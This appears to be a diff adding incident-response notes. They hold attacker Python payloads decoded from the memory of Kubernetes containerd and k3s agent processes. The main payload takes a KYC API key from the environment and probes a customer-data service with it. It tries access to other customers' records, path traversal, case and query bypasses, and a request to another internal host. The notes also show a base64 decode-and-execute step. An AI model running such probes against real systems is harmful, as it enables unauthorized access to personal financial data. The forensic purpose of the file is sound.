@@ -1,0 +1,35 @@
+# Attacker scripts executed inside k8s pods (decoded from base64 in k8s02 containerd/agent memory)
+# Source: k8s02-containerd (3510) + k8s02-k3s-agent (882)
+
+===== [containerd] decoded payload =====
+import subprocess,sys
+r=subprocess.run('print(1+1)',shell=True,capture_output=True,timeout=55)
+sys.stdout.write(r.stdout.decode('utf-8','replace')+r.stderr.decode('utf-8','replace'))
+
+
+===== [containerd] decoded payload =====
+import subprocess,sys
+r=subprocess.run(['python3','-c','import urllib.request as u, os\nK=os.environ.get("KYC_API_KEY","")\nprint("KEYLEN",len(K))\ndef g(url,key=None):\n    r=u.Request(url)\n    if key: r.add_header("X-Api-Key",key)\n    try:\n        x=u.urlopen(r,timeout=6); return x.status,x.read()[:150]\n    except Exception as e:\n        return getattr(e,"code","ERR"),(e.read()[:150] if hasattr(e,"read") else str(e).encode())\nb="http://127.0.0.1:8080"\nfor n,p,k in [("root-nokey","/",None),("health-nokey","/health",None),("list-nokey","/kyc/CUS-100007",None),("file-nokey","/kyc/CUS-100007/kyc.json",None),("list-wrong","/kyc/CUS-100007","wrong"),("list-key","/kyc/CUS-100007",K),("file-key","/kyc/CUS-100007/kyc.json",K),("cust2-key","/kyc/CUS-100014/kyc.json",K),("traversal","/kyc/CUS-100007/../../kyc.py",K),("upper","/KYC/CUS-100007/kyc.json",K),("query","/kyc/CUS-100007/kyc.json?x=1",K),("rootq","/?x=1",None)]:\n    s,bb=g(b+p,k); print(n,s,repr(bb[:45]))\ntry:\n    x=u.urlopen("http://10.10.1.30/api/track?ref=TX88000013",timeout=6); print("cross-mizanpay",x.status,x.read()[:130])\nexcept Exception as e: print("cross-mizanpay","ERR",str(e)[:90])\n'],capture_output=True,timeout=55)
+sys.stdout.write(r.stdout.decode('utf-8','replace')+r.stderr.decode('utf-8','replace'))
+
+
+===== [agent] decoded payload =====
+import subprocess,sys
+r=subprocess.run(['python3','-c','print(1+1)'],capture_output=True,timeout=55)
+sys.stdout.write(r.stdout.decode('utf-8','replace')+r.stderr.decode('utf-8','replace'))
+
+
+[containerd] tk ref: /tmp/tk.b64\u003e/tmp/tk.py;python3\t/tmp/tk.py\n"],"env":["PATH=/usr/l
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64y
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
+[containerd] tk ref: /tmp/tk.b64
